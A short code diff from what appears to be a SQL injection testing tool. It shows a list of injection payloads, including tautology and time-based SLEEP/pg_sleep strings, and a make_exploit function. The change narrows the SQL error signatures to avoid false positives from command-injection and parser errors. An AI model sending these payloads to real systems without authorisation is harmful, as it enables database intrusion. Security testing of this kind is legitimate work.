@@ -18,7 +18,10 @@ PAYLOADS = ["' OR '1'='1", "' OR 1=1 --", '" OR "1"="1', "'"]
 TIMED = ["' AND SLEEP(3)-- ", "' OR SLEEP(3)-- ", "1 AND SLEEP(3)", "'; SELECT pg_sleep(3)--", "1; SELECT pg_sleep(3)"]
 PAYLOADS += TIMED
 DEFAULT_PAYLOAD = PAYLOADS[0]
-SQL_ERRORS = ("sql", "sqlite", "syntax error", "psycopg", "mysql", "ora-0", "unterminated")
+# SQL-specific only: bare "syntax error" / "unterminated" also appear in shell and JSON parser errors (a false positive seen on a
+# command-injection route)
+SQL_ERRORS = ("sqlite", "sql syntax", "sqlstate", "sqlalchemy", "psycopg", "mysql", "mariadb", "ora-0", "pg_query", "syntax error at or near",
+              "unrecognized token", "unclosed quotation mark", "unterminated quoted string at or near", "near \"", "odbc")
 
 
 def make_exploit(route="/user", param="name", payload=DEFAULT_PAYLOAD, legit="alice", cfg=None, ctx=None):
